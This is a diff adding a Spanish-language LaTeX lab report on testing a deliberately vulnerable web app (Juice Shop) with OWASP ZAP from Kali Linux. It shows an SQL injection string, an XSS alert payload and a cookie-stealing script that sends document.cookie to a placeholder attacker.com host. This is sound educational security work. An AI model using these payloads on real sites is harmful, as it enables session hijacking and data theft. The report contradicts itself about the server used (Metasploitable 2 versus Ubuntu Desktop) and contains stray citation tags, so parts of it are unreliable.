@@ -1,0 +1,578 @@
+\documentclass[journal]{IEEEtran}
+\usepackage{csquotes}
+
+
+\usepackage[style=apa,backend=biber]{biblatex}
+\usepackage{tikz}
+\usepackage{float}
+\usepackage{hyperref}
+
+\usepackage{csquotes}
+\usepackage[style=apa,backend=biber]{biblatex}
+
+\addbibresource{ref.bib}
+
+\usetikzlibrary{positioning, shapes, arrows}
+
+% --- INICIO DEL DOCUMENTO ---
+\begin{document}
+
+% --- INICIO DE LA CARÁTULA ---
+
+\begin{titlepage}
+    \centering
+      \includegraphics[width=0.3\linewidth]{img/espe.png}
+    
+    \par
+    \vspace{1cm}
+    {\Huge \bfseries Universidad de las Fuerzas Armadas - ESPE\par}
+    \vspace{0.5cm}
+    {\LARGE \bfseries Departamento de Ciencias de la Computación\par}
+    \vspace{2.5cm}
+    {\Huge \bfseries Práctica de Laboratorio No. 6\par}
+    \vspace{1.5cm}
+    {\LARGE \bfseries Tema:\par}
+    {\LARGE Seguridad de Aplicaciones en Internet con OWASP ZAP
+
+ \par}
+    \vspace{2cm}
+
+    \begin{minipage}{0.8\textwidth} 
+        \begin{flushleft} \large
+            \textbf{Integrantes:} \\
+            \begin{itemize}
+                \item Díaz Antun Stefany Maricela
+
+            \end{itemize}
+            \vspace{0.5cm}
+
+            \textbf{Carrera / Asignatura:} \\
+            Ingeniería de Software / Ingeniería de Seguridad del Software \\
+            \vspace{0.5cm}
+
+            \textbf{NRC:} 30808
+            \vspace{0.5cm}
+
+            \textbf{Nombre del profesor:} \\
+            Walter Fuertes, PhD \\
+        \end{flushleft}
+    \end{minipage}
+
+    \vfill
+    {\large \bfseries Fecha de presentación: \today}
+\end{titlepage}
+% --- FIN DE LA CARÁTULA ---
+
+\onecolumn
+
+\pagenumbering{roman} 
+\tableofcontents
+\vspace{2cm}
+\newpage
+
+\listoffigures 
+
+\twocolumn
+
+\pagenumbering{arabic}
+\newpage
+
+\section{Introducción}
+
+La seguridad en aplicaciones web es un aspecto fundamental dentro de la ingeniería de seguridad del software, debido a que muchas vulnerabilidades pueden ser explotadas a través del navegador o mediante solicitudes HTTP manipuladas. Ataques como inyección SQL, Cross-Site Scripting e inyección de código JavaScript pueden afectar la confidencialidad, integridad y disponibilidad de la información.
+
+En esta práctica se utilizará OWASP ZAP como herramienta de análisis de seguridad web. OWASP ZAP permite interceptar tráfico, realizar análisis pasivo, ejecutar escaneos activos y generar reportes técnicos con hallazgos de seguridad. Su uso resulta útil para identificar vulnerabilidades comunes en aplicaciones web inseguras dentro de un entorno controlado.
+
+La guía original plantea el uso de Ubuntu Server para alojar DVWA o OWASP Juice Shop. Sin embargo, debido a que no se dispone de una máquina Ubuntu Server, se utilizará Metasploitable 2 como servidor vulnerable. Esta adaptación permite mantener el objetivo principal de la práctica, ya que Metasploitable 2 incluye servicios y aplicaciones inseguras que pueden ser analizadas desde Kali Linux.
+
+Durante el laboratorio se trabajará con Kali Linux para ejecutar OWASP ZAP, configurar el navegador mediante proxy, explorar la aplicación vulnerable y revisar alertas generadas por la herramienta. Además, se analizarán vulnerabilidades como inyección SQL y XSS, considerando su impacto y posibles medidas de mitigación.
+
+\section{Objetivos}
+
+\subsection{Objetivo General}
+
+Analizar la seguridad de una aplicación web vulnerable mediante OWASP ZAP en un entorno controlado, identificando posibles vulnerabilidades y generando un reporte técnico con hallazgos y recomendaciones.
+
+\subsection{Objetivos Específicos}
+
+\begin{itemize}
+    \item Comprender los fundamentos de seguridad en aplicaciones web y su relación con vulnerabilidades comunes.
+
+    \item Utilizar OWASP ZAP para interceptar y analizar tráfico HTTP generado desde el navegador.
+
+    \item Configurar un entorno de prueba utilizando Kali Linux como máquina de análisis y Metasploitable 2 como servidor vulnerable.
+
+    \item Identificar vulnerabilidades asociadas a SQL Injection, Cross-Site Scripting e inyección de código JavaScript.
+
+    \item Revisar las alertas generadas por OWASP ZAP y clasificar los hallazgos según su nivel de riesgo.
+
+    \item Elaborar un reporte técnico con vulnerabilidades detectadas, evidencia y recomendaciones de mitigación.
+\end{itemize}
+
+\section{Topología de Prueba}
+
+La práctica se desarrollará en un entorno virtual controlado compuesto por Kali Linux y Metasploitable 2. Kali Linux será utilizado como máquina de análisis, desde donde se ejecutará OWASP ZAP y se configurará el navegador para interceptar tráfico. Metasploitable 2 será utilizado como servidor vulnerable, reemplazando a Ubuntu Server debido a la disponibilidad del entorno.
+
+\begin{table}[H]
+\centering
+\caption{Adaptación de máquinas utilizadas en la práctica}
+\label{tab:adaptacion_owasp_zap}
+\begin{tabular}{|p{0.32\linewidth}|p{0.58\linewidth}|}
+\hline
+\textbf{Elemento de la guía} & \textbf{Adaptación realizada} \\ \hline
+Ubuntu Server & Reemplazado por Ubuntu Desktop para alojar la aplicación vulnerable. \\ \hline
+Ubuntu Desktop/Kali Linux & Kali Linux utilizado para ejecutar OWASP ZAP y analizar la aplicación. \\ \hline
+DVWA o Juice Shop & Aplicación vulnerable instalada o ejecutada en Ubuntu Desktop. \\ \hline
+OWASP ZAP & Ejecutado desde Kali Linux como proxy y herramienta de análisis. \\ \hline
+\end{tabular}
+\end{table}
+
+\section{Marco Teórico}
+
+\subsection{Seguridad en aplicaciones web}
+
+La seguridad en aplicaciones web se enfoca en proteger los sistemas que funcionan a través de navegadores, servidores, bases de datos y comunicaciones HTTP. Estas aplicaciones suelen manejar información sensible, como credenciales, sesiones, formularios, datos personales y operaciones internas del sistema.
+
+Según \textcite{saucedo2015aplicacionesweb}, ``las aplicaciones web pueden presentar vulnerabilidades explotables por atacantes''. Esto significa que una aplicación mal configurada o desarrollada sin controles adecuados puede ser utilizada para acceder, modificar o robar información.
+
+En esta práctica, la seguridad web se analiza mediante una aplicación vulnerable ejecutada en un entorno controlado. Debido a que no se dispone de Ubuntu Server, se utilizará Ubuntu Desktop como servidor de la aplicación vulnerable, mientras que Kali Linux será empleado para ejecutar OWASP ZAP y realizar las pruebas de análisis.
+
+Tal como se observa en la Figura \ref{fig:seguridad_aplicaciones_web}, una aplicación web puede estar expuesta a distintos tipos de ataques si no valida correctamente las entradas, sesiones y comunicaciones.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.7\linewidth]{img/seguridad_aplicaciones_web.png}
+    \caption{Elementos principales de seguridad en aplicaciones web.}
+    \label{fig:seguridad_aplicaciones_web}
+\end{figure}
+
+\subsection{OWASP y aplicaciones vulnerables}
+
+OWASP significa \textit{Open Worldwide Application Security Project}, en español, Proyecto Abierto de Seguridad en Aplicaciones Web. Es una comunidad enfocada en mejorar la seguridad del software mediante guías, herramientas, listas de riesgos y aplicaciones de entrenamiento.
+
+Entre sus recursos se encuentran herramientas como OWASP ZAP y aplicaciones intencionalmente vulnerables como OWASP Juice Shop. Estas aplicaciones permiten practicar pruebas de seguridad sin afectar sistemas reales.
+
+Según la guía de laboratorio, las aplicaciones vulnerables recomendadas son DVWA y OWASP Juice Shop, ya que permiten probar vulnerabilidades como SQL Injection, XSS e inyección de código JavaScript dentro de un ambiente seguro. :contentReference[oaicite:1]{index=1}
+
+Tal como se observa en la Figura \ref{fig:owasp_aplicaciones_vulnerables}, OWASP proporciona recursos tanto para analizar aplicaciones como para practicar con entornos vulnerables de forma controlada.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.88\linewidth]{img/owasp_aplicaciones_vulnerables.png}
+    \caption{Relación entre OWASP, herramientas de análisis y aplicaciones vulnerables.}
+    \label{fig:owasp_aplicaciones_vulnerables}
+\end{figure}
+
+\subsection{OWASP ZAP}
+
+OWASP ZAP, también conocido como Zed Attack Proxy, es una herramienta de código abierto utilizada para realizar pruebas de seguridad en aplicaciones web. Funciona como un proxy entre el navegador y la aplicación, permitiendo interceptar, analizar y modificar solicitudes y respuestas HTTP.
+
+Según \textcite{maniraj2024owaspzap}, ``OWASP ZAP permite realizar pruebas completas de seguridad web''. Esto significa que la herramienta puede emplearse para análisis pasivo, escaneo activo, detección de vulnerabilidades y generación de reportes técnicos.
+
+En esta práctica, OWASP ZAP se utilizará desde Kali Linux. El navegador será configurado para enviar el tráfico a través del proxy local de ZAP, generalmente mediante la dirección \texttt{127.0.0.1} y el puerto \texttt{8080}. De esta manera, la herramienta podrá registrar las solicitudes realizadas hacia la aplicación vulnerable.
+
+\begin{table}[H]
+\centering
+\caption{Funciones principales de OWASP ZAP}
+\label{tab:funciones_owasp_zap}
+\begin{tabular}{|p{0.32\linewidth}|p{0.58\linewidth}|}
+\hline
+\textbf{Función} & \textbf{Descripción} \\ \hline
+Proxy local & Intercepta el tráfico entre navegador y aplicación web. \\ \hline
+Análisis pasivo & Revisa tráfico sin modificar solicitudes ni atacar directamente. \\ \hline
+Escaneo activo & Envía pruebas controladas para identificar vulnerabilidades. \\ \hline
+Alertas & Clasifica posibles riesgos encontrados durante el análisis. \\ \hline
+Reporte & Genera informes técnicos con hallazgos y recomendaciones. \\ \hline
+\end{tabular}
+\end{table}
+
+Tal como se observa en la Figura \ref{fig:owasp_zap_proxy}, OWASP ZAP se ubica entre el navegador y la aplicación web para interceptar y analizar el tráfico.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.88\linewidth]{img/owasp_zap_proxy.png}
+    \caption{Funcionamiento de OWASP ZAP como proxy de análisis web.}
+    \label{fig:owasp_zap_proxy}
+\end{figure}
+
+\subsection{SQL Injection}
+
+SQL Injection, en español, inyección SQL, es una vulnerabilidad que ocurre cuando una aplicación permite que datos ingresados por el usuario sean interpretados como parte de una consulta SQL. Esto puede permitir consultar, modificar o eliminar información de la base de datos sin autorización.
+
+Según \textcite{shar2012sqlinjection}, ``la inyección SQL permite alterar consultas mediante entradas maliciosas''. Esto indica que el problema se produce cuando la aplicación no valida ni parametriza correctamente los datos enviados por el usuario.
+
+En la guía de laboratorio se propone probar una cadena como \texttt{' OR 1=1 --} dentro de un módulo de SQL Injection. Esta entrada busca modificar la lógica de una consulta para obtener resultados que normalmente no deberían mostrarse. :contentReference[oaicite:2]{index=2}
+
+Tal como se observa en la Figura \ref{fig:sql_injection}, el atacante introduce una cadena maliciosa en un formulario y la aplicación vulnerable la envía a la base de datos como parte de una consulta.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.6\linewidth]{img/sql_injection.png}
+    \caption{Funcionamiento general de una vulnerabilidad SQL Injection.}
+    \label{fig:sql_injection}
+\end{figure}
+
+\subsection{Cross-Site Scripting}
+
+Cross-Site Scripting, abreviado como XSS, es una vulnerabilidad que permite inyectar código JavaScript en una aplicación web para que se ejecute en el navegador de otro usuario. Este ataque puede utilizarse para mostrar alertas, modificar contenido, robar cookies o redirigir a páginas maliciosas.
+
+Según \textcite{spett2005xss}, ``XSS permite ejecutar scripts en el navegador de la víctima''. Esto significa que el riesgo no afecta únicamente al servidor, sino también a los usuarios que interactúan con la aplicación vulnerable.
+
+En la práctica se probará un ejemplo controlado de XSS reflejado mediante una cadena como:
+
+\begin{verbatim}
+<script>alert('XSS')</script>
+\end{verbatim}
+
+Este ejemplo permite verificar si la aplicación ejecuta código ingresado por el usuario sin sanitización adecuada.
+
+Tal como se observa en la Figura \ref{fig:xss_funcionamiento}, el código malicioso se inserta en la aplicación y luego se ejecuta en el navegador del usuario.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.6\linewidth]{img/xss_funcionamiento.png}
+    \caption{Funcionamiento general de una vulnerabilidad Cross-Site Scripting.}
+    \label{fig:xss_funcionamiento}
+\end{figure}
+
+\subsection{Inyección de JavaScript y robo de cookies}
+
+La inyección de código JavaScript consiste en insertar instrucciones dentro de una aplicación web para manipular el comportamiento del navegador. Cuando una aplicación no valida correctamente las entradas del usuario, un atacante puede introducir scripts que accedan al DOM, modifiquen la página o intenten obtener información sensible.
+
+Una de las consecuencias más graves de un XSS o de una inyección JavaScript es el robo de cookies de sesión. Las cookies pueden almacenar identificadores de sesión, por lo que su exposición puede permitir ataques de suplantación de usuario.
+
+Según \textcite{saucedo2015aplicacionesweb}, ``los ataques web pueden comprometer sesiones de usuario''. Esto se relaciona con la práctica porque la guía plantea analizar el riesgo de robo de cookies mediante scripts maliciosos. :contentReference[oaicite:3]{index=3}
+
+Por seguridad, en este informe el robo de cookies se analiza únicamente de manera conceptual. No se ejecutan scripts dirigidos a servidores reales ni se recolecta información de usuarios.
+
+Tal como se observa en la Figura \ref{fig:robo_cookies_js}, un script malicioso podría intentar enviar información del navegador hacia un servidor externo si la aplicación permite la ejecución de JavaScript no controlado.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.88\linewidth]{img/robo_cookies_js.png}
+    \caption{Riesgo conceptual de robo de cookies mediante JavaScript malicioso.}
+    \label{fig:robo_cookies_js}
+\end{figure}
+
+\subsection{Proxy local y análisis de tráfico web}
+
+Un proxy local es un intermediario que recibe las solicitudes del navegador y las reenvía hacia la aplicación web. En el contexto de pruebas de seguridad, el proxy permite observar encabezados, parámetros, cookies, métodos HTTP y respuestas del servidor.
+
+Según \textcite{boettner2022proxy}, ``un proxy local permite mejorar el análisis de seguridad web''. Esto significa que el tráfico puede ser inspeccionado antes de llegar al servidor o antes de regresar al navegador.
+
+OWASP ZAP utiliza este enfoque para capturar tráfico y generar alertas. En esta práctica, el navegador será configurado para utilizar el proxy \texttt{127.0.0.1:8080}, permitiendo que las solicitudes hacia la aplicación vulnerable sean analizadas.
+
+Tal como se observa en la Figura \ref{fig:proxy_local_zap}, el navegador envía sus solicitudes al proxy local, y ZAP se encarga de reenviarlas hacia la aplicación mientras registra los eventos.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.7\linewidth]{img/proxy_local_zap.png}
+    \caption{Uso de un proxy local para analizar tráfico web mediante OWASP ZAP.}
+    \label{fig:proxy_local_zap}
+\end{figure}
+
+\subsection{Reporte de hallazgos}
+
+Un reporte de hallazgos es el documento final donde se resumen las vulnerabilidades encontradas durante una prueba de seguridad. Este reporte debe incluir el tipo de vulnerabilidad, nivel de severidad, URL afectada, evidencia y recomendaciones de mitigación.
+
+Según \textcite{juliadi2025webpentest}, ``los reportes integrados ayudan a organizar hallazgos de pruebas web''. Esto significa que una prueba de seguridad no termina con la detección, sino con la documentación clara de los riesgos encontrados.
+
+La guía de laboratorio solicita generar un reporte automático desde OWASP ZAP en formato HTML e identificar el tipo de vulnerabilidad, severidad, URL afectada y recomendación de mitigación. :contentReference[oaicite:4]{index=4}
+
+Tal como se observa en la Figura \ref{fig:reporte_hallazgos_zap}, el reporte permite organizar los resultados para que puedan ser revisados y corregidos posteriormente.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.5\linewidth]{img/reporte_hallazgos_zap.png}
+    \caption{Estructura básica de un reporte de hallazgos generado con OWASP ZAP.}
+    \label{fig:reporte_hallazgos_zap}
+\end{figure}
+
+\section{Desarrollo}
+
+\subsection{Configuración del entorno de prueba}
+
+La primera parte de la práctica consistió en preparar el entorno virtual para el análisis de seguridad web. La guía original plantea el uso de Ubuntu Server como servidor de la aplicación vulnerable; sin embargo, debido a que no se disponía de dicha máquina, se utilizó Ubuntu Desktop como servidor. Kali Linux fue utilizado como máquina de análisis, desde donde se ejecutó OWASP ZAP y se configuró el navegador para interceptar el tráfico.
+
+\subsubsection{Verificación de direcciones IP}
+
+Inicialmente, se verificaron las direcciones IP de Ubuntu Desktop y Kali Linux. Esta información fue necesaria para comprobar la conectividad entre ambas máquinas y acceder a la aplicación vulnerable desde el navegador de Kali.
+
+\begin{verbatim}
+ip a
+\end{verbatim}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/ip_ubuntu_desktop.png}
+    \caption{Verificación de dirección IP en Ubuntu Desktop.}
+    \label{fig:ip_ubuntu_desktop}
+\end{figure}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/ip_kali.png}
+    \caption{Verificación de dirección IP en Kali Linux.}
+    \label{fig:ip_kali_owasp}
+\end{figure}
+
+\subsubsection{Comprobación de conectividad}
+
+Después de identificar las direcciones IP, se realizó una prueba de conectividad desde Kali Linux hacia Ubuntu Desktop mediante el comando \texttt{ping}.
+
+\begin{verbatim}
+ping -c 4 IP_UBUNTU_DESKTOP
+\end{verbatim}
+
+Esta prueba permitió comprobar que ambas máquinas se encontraban dentro de la misma red virtual y podían comunicarse correctamente.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/conectividad_ping.png}
+    \caption{Prueba de conectividad entre Kali Linux y Ubuntu Desktop.}
+    \label{fig:conectividad_ping}
+\end{figure}
+
+\subsection{Ejecución de la aplicación vulnerable}
+
+La segunda parte consistió en ejecutar una aplicación web vulnerable en Ubuntu Desktop. Esta aplicación fue utilizada como objetivo de análisis para OWASP ZAP. En lugar de Ubuntu Server, Ubuntu Desktop cumplió la función de servidor vulnerable dentro del entorno controlado.
+
+En caso de utilizar OWASP Juice Shop mediante Docker, se ejecutó el siguiente comando:
+
+\begin{verbatim}
+docker run --rm -p 3000:3000 bkimminich/juice-shop
+\end{verbatim}
+
+Luego, desde Kali Linux se accedió a la aplicación mediante la dirección IP de Ubuntu Desktop y el puerto correspondiente.
+
+\begin{verbatim}
+http://IP_UBUNTU_DESKTOP:3000
+\end{verbatim}
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/app_vulnerable_funcionando.png}
+    \caption{Aplicación vulnerable ejecutándose en Ubuntu Desktop.}
+    \label{fig:app_vulnerable_funcionando}
+\end{figure}
+
+\subsection{Configuración de OWASP ZAP en Kali Linux}
+
+La tercera parte de la práctica consistió en abrir OWASP ZAP desde Kali Linux. Esta herramienta fue utilizada como proxy de análisis entre el navegador y la aplicación vulnerable.
+
+\begin{verbatim}
+zaproxy
+\end{verbatim}
+
+Al iniciar la herramienta, se seleccionó la opción de no persistir la sesión, debido a que el análisis se realizó únicamente con fines de laboratorio.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/owasp_zap_inicio.png}
+    \caption{Inicio de OWASP ZAP en Kali Linux.}
+    \label{fig:owasp_zap_inicio}
+\end{figure}
+
+\subsubsection{Configuración del navegador como proxy}
+
+Posteriormente, se configuró el navegador de Kali Linux para que el tráfico HTTP pasara por OWASP ZAP. Para ello, se estableció el proxy manual con la dirección local \texttt{127.0.0.1} y el puerto \texttt{8080}.
+
+\begin{verbatim}
+HTTP Proxy: 127.0.0.1
+Port: 8080
+\end{verbatim}
+
+Esta configuración permitió que ZAP registrara las solicitudes y respuestas generadas durante la navegación en la aplicación vulnerable.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/proxy_navegador_zap.png}
+    \caption{Configuración del navegador para utilizar OWASP ZAP como proxy.}
+    \label{fig:proxy_navegador_zap}
+\end{figure}
+
+\subsection{Exploración de la aplicación con OWASP ZAP}
+
+Después de configurar el proxy, se accedió a la aplicación vulnerable desde el navegador de Kali Linux. Durante la navegación, OWASP ZAP interceptó y registró el tráfico HTTP generado entre el navegador y el servidor.
+
+\begin{verbatim}
+http://IP_UBUNTU_DESKTOP:3000
+\end{verbatim}
+
+Se exploraron diferentes módulos y rutas de la aplicación para que ZAP pudiera registrar solicitudes, parámetros, encabezados y respuestas del servidor.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/zap_trafico_interceptado.png}
+    \caption{Tráfico HTTP interceptado por OWASP ZAP durante la exploración de la aplicación.}
+    \label{fig:zap_trafico_interceptado}
+\end{figure}
+
+\subsection{Detección y análisis de vulnerabilidades}
+
+La siguiente parte de la práctica consistió en realizar pruebas controladas sobre la aplicación vulnerable para identificar posibles fallos de seguridad, como SQL Injection y Cross-Site Scripting.
+
+\subsubsection{Prueba de SQL Injection}
+
+Se probó una entrada típica de SQL Injection en un campo de búsqueda o autenticación de la aplicación vulnerable.
+
+\begin{verbatim}
+' OR 1=1 --
+\end{verbatim}
+
+Esta entrada busca alterar la lógica de una consulta SQL cuando la aplicación no valida correctamente los datos ingresados por el usuario.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/sql_injection_prueba.png}
+    \caption{Prueba controlada de SQL Injection en la aplicación vulnerable.}
+    \label{fig:sql_injection_prueba}
+\end{figure}
+
+Posteriormente, se revisaron las alertas generadas por OWASP ZAP para identificar si la herramienta detectó parámetros vulnerables o posibles riesgos asociados a inyección SQL.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/zap_alerta_sql.png}
+    \caption{Alerta generada por OWASP ZAP asociada a posible SQL Injection.}
+    \label{fig:zap_alerta_sql}
+\end{figure}
+
+\subsubsection{Prueba de Cross-Site Scripting}
+
+También se realizó una prueba controlada de Cross-Site Scripting mediante la inserción de un script básico en un campo de entrada de la aplicación.
+
+\begin{verbatim}
+<script>alert('XSS')</script>
+\end{verbatim}
+
+Esta prueba permitió verificar si la aplicación ejecutaba código JavaScript ingresado por el usuario sin aplicar validación o sanitización adecuada.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/xss_prueba.png}
+    \caption{Prueba controlada de Cross-Site Scripting en la aplicación vulnerable.}
+    \label{fig:xss_prueba}
+\end{figure}
+
+Luego, se revisaron las alertas de OWASP ZAP relacionadas con XSS o ejecución de scripts en el navegador.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/zap_alerta_xss.png}
+    \caption{Alerta generada por OWASP ZAP asociada a posible Cross-Site Scripting.}
+    \label{fig:zap_alerta_xss}
+\end{figure}
+
+\subsubsection{Análisis conceptual de robo de cookies}
+
+La guía plantea analizar cómo un script malicioso podría ser utilizado para robar cookies de sesión. En esta práctica, este punto se abordó de manera conceptual y no se ejecutó un robo real de información.
+
+Un script malicioso podría intentar leer cookies mediante \texttt{document.cookie} y enviarlas a un servidor externo. Sin embargo, este comportamiento representa un riesgo ético y de seguridad, por lo que solo fue analizado como posible impacto de una vulnerabilidad XSS.
+
+\begin{verbatim}
+<script>
+document.location=
+'http://attacker.com/steal.php?cookie='
++document.cookie
+</script>
+\end{verbatim}
+
+El análisis permitió comprender que una vulnerabilidad XSS puede afectar la confidencialidad de las sesiones de usuario, especialmente si las cookies no cuentan con controles como \texttt{HttpOnly}, \texttt{Secure} o \texttt{SameSite}.
+
+\subsection{Generación del reporte de hallazgos}
+
+Finalmente, se generó un reporte desde OWASP ZAP en formato HTML. Este reporte permitió documentar los hallazgos detectados durante la exploración y análisis de la aplicación vulnerable.
+
+\begin{verbatim}
+Report > Generate HTML Report
+\end{verbatim}
+
+En el reporte se revisaron elementos como el tipo de vulnerabilidad, nivel de severidad, URL afectada y recomendaciones de mitigación.
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.95\linewidth]{img/reporte_zap_generado.png}
+    \caption{Generación de reporte de hallazgos mediante OWASP ZAP.}
+    \label{fig:reporte_zap_generado}
+\end{figure}
+
+\section{Análisis de resultados}
+
+Durante la práctica se logró configurar un entorno adaptado para el análisis de seguridad web. Ubuntu Desktop cumplió la función de servidor vulnerable, mientras que Kali Linux fue utilizado como máquina de análisis con OWASP ZAP. Esta adaptación permitió mantener el objetivo principal del laboratorio a pesar de no contar con Ubuntu Server.
+
+La configuración del proxy en el navegador permitió que OWASP ZAP interceptara el tráfico generado durante la navegación. Esto evidenció el funcionamiento de ZAP como intermediario entre el cliente y la aplicación web, permitiendo observar solicitudes, respuestas, encabezados y parámetros.
+
+Las pruebas de SQL Injection y XSS permitieron analizar cómo entradas maliciosas pueden afectar aplicaciones que no validan correctamente los datos ingresados por el usuario. Aunque las pruebas fueron realizadas en un entorno controlado, permitieron comprender el impacto que estas vulnerabilidades podrían tener en aplicaciones reales.
+
+El análisis conceptual del robo de cookies permitió relacionar una vulnerabilidad XSS con riesgos sobre la confidencialidad de sesiones. Este punto fue tratado únicamente desde una perspectiva académica, sin recolectar información real ni ejecutar acciones contra terceros.
+
+Finalmente, el reporte generado por OWASP ZAP permitió organizar los hallazgos de seguridad según su tipo, severidad, URL afectada y recomendación. Esto demuestra la importancia de documentar los resultados de una prueba de seguridad para facilitar su análisis y corrección posterior.
+
+\section{Actividad para investigación en casa}
+
+\subsection{Comparación de herramientas de análisis de seguridad web}
+
+Además de OWASP ZAP, existen otras herramientas utilizadas para el análisis de seguridad en aplicaciones web. Entre ellas se encuentran Burp Suite, Nikto y Wapiti. Estas herramientas permiten identificar vulnerabilidades, analizar solicitudes HTTP, revisar configuraciones inseguras y apoyar pruebas de penetración en entornos autorizados.
+
+\begin{table}[H]
+\centering
+\caption{Comparación de herramientas similares a OWASP ZAP}
+\label{tab:comparacion_herramientas_web}
+\begin{tabular}{|p{0.18\linewidth}|p{0.25\linewidth}|p{0.23\linewidth}|p{0.24\linewidth}|}
+\hline
+\textbf{Herramienta} & \textbf{Características principales} & \textbf{Ventajas} & \textbf{Desventajas} \\ \hline
+OWASP ZAP & Proxy de análisis, escaneo pasivo, escaneo activo y generación de reportes. & Es gratuita, de código abierto y adecuada para aprendizaje. & Puede requerir configuración previa del proxy y conocimiento básico de seguridad web. \\ \hline
+Burp Suite & Proxy web, repetidor, intruder, escáner y herramientas manuales de prueba. & Muy completa para pruebas profesionales y análisis manual. & Algunas funciones avanzadas son de pago. \\ \hline
+Nikto & Escáner de servidores web enfocado en configuraciones inseguras y archivos expuestos. & Fácil de usar desde terminal y útil para revisiones rápidas. & No ofrece la misma interacción visual ni proxy avanzado que ZAP. \\ \hline
+Wapiti & Escáner de vulnerabilidades web que analiza URLs y parámetros. & Automatiza pruebas comunes como XSS o SQL Injection. & Puede generar falsos positivos y requiere validar manualmente los hallazgos. \\ \hline
+\end{tabular}
+\end{table}
+
+OWASP ZAP se diferencia porque combina análisis pasivo, escaneo activo, proxy local y generación de reportes en una herramienta gratuita. Burp Suite ofrece funciones similares y es muy utilizada profesionalmente, aunque varias opciones avanzadas requieren licencia. Nikto es más directo para revisar servidores web, mientras que Wapiti se enfoca en pruebas automatizadas sobre parámetros y rutas de una aplicación.
+
+En conclusión, OWASP ZAP resulta adecuado para entornos académicos y pruebas iniciales de seguridad web, mientras que Burp Suite puede ser más útil en auditorías profesionales avanzadas. Nikto y Wapiti sirven como herramientas complementarias para validar configuraciones y detectar vulnerabilidades comunes.
+
+\section{Conclusiones}
+
+\begin{itemize}
+    \item La práctica permitió comprender la importancia de analizar la seguridad de aplicaciones web antes de exponerlas en entornos reales. Vulnerabilidades como SQL Injection y Cross-Site Scripting pueden comprometer información sensible, sesiones de usuario y el funcionamiento de la aplicación.
+
+    \item Se configuró un entorno adaptado en el que Ubuntu Desktop cumplió la función de servidor vulnerable y Kali Linux fue utilizado como máquina de análisis con OWASP ZAP. Esta adaptación permitió cumplir el objetivo principal de la práctica, a pesar de no disponer de Ubuntu Server.
+
+    \item OWASP ZAP permitió interceptar tráfico HTTP entre el navegador y la aplicación vulnerable mediante la configuración de un proxy local. Esto facilitó la observación de solicitudes, respuestas, parámetros y alertas generadas durante la navegación.
+
+    \item Las pruebas de SQL Injection y Cross-Site Scripting permitieron identificar cómo entradas maliciosas pueden afectar una aplicación cuando no existen controles adecuados de validación y sanitización.
+
+    \item El análisis conceptual del robo de cookies permitió comprender que una vulnerabilidad XSS puede tener consecuencias graves, como la exposición de sesiones de usuario. Por esta razón, este tipo de riesgo debe ser considerado desde la fase de diseño y desarrollo del software.
+
+    \item La generación del reporte de OWASP ZAP permitió organizar los hallazgos de seguridad según su severidad, URL afectada y recomendaciones. Esto evidencia la importancia de documentar técnicamente los resultados de una prueba de seguridad.
+
+    \item La comparación con herramientas como Burp Suite, Nikto y Wapiti permitió reconocer que OWASP ZAP es una alternativa adecuada para aprendizaje y análisis inicial, mientras que otras herramientas pueden complementar auditorías más específicas o avanzadas.
+\end{itemize}
+
+\section{Recomendaciones}
+
+\begin{itemize}
+    \item Realizar pruebas de seguridad web únicamente en entornos controlados, aplicaciones propias o laboratorios vulnerables autorizados, como OWASP Juice Shop o DVWA.
+
+    \item Verificar la conectividad entre las máquinas virtuales antes de iniciar el análisis, ya que OWASP ZAP necesita acceder correctamente a la aplicación vulnerable para interceptar tráfico.
+
+    \item Configurar correctamente el proxy del navegador con la dirección \texttt{127.0.0.1} y el puerto \texttt{8080}, para asegurar que las solicitudes pasen por OWASP ZAP.
+
+    \item Complementar las alertas automáticas de OWASP ZAP con revisión manual, debido a que las herramientas de escaneo pueden generar falsos positivos o no detectar todas las vulnerabilidades.
+
+    \item Aplicar validación y sanitización de entradas para reducir riesgos de SQL Injection, XSS e inyección de JavaScript.
+
+    \item Proteger las cookies de sesión mediante atributos como \texttt{HttpOnly}, \texttt{Secure} y \texttt{SameSite}, especialmente en aplicaciones que manejan autenticación.
+
+    \item Generar reportes técnicos después de cada análisis, incluyendo evidencia, severidad, URL afectada y recomendaciones de mitigación.
+
+    \item Utilizar OWASP ZAP junto con herramientas complementarias como Burp Suite, Nikto o Wapiti para obtener una evaluación más completa de la seguridad de una aplicación web.
+\end{itemize}
+
+
+\printbibliography[title={Referencias Bibliográficas}]
+
+
+\end{document}
